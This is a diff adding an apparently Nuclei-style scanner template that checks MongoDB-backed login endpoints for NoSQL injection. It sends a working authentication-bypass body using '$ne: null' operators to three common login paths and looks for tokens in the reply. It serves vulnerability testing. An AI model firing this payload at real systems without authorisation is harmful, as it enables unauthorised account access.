@@ -1,0 +1,54 @@
+id: nosql-injection-mongodb
+
+info:
+  name: NoSQL Injection (MongoDB)
+  author: 1Sam3
+  severity: high
+  description: Detects NoSQL injection in MongoDB-backed endpoints via $ne/$regex.
+  reference:
+    - https://owasp.org/www-policy/cheatsheet/nosql-security
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N
+    cvss-score: 9.1
+    cwe-id: CWE-943
+  tags: nosql,mongodb,injection,dast
+  metadata:
+    max-request: 4
+
+http:
+  - method: POST
+    path:
+      - "{{BaseURL}}/api/login"
+      - "{{BaseURL}}/login"
+      - "{{BaseURL}}/api/auth"
+
+    headers:
+      Content-Type: "application/json"
+      User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+
+    body: '{"username":{"$ne":null},"password":{"$ne":null}}'
+
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        part: body
+        words:
+          - '"token"'
+          - '"access_token"'
+          - '"session"'
+          - '"authenticated":true'
+        condition: or
+
+      - type: word
+        part: body
+        words:
+          - '"error"'
+          - '"unauthorized"'
+          - '"invalid"'
+        negative: true
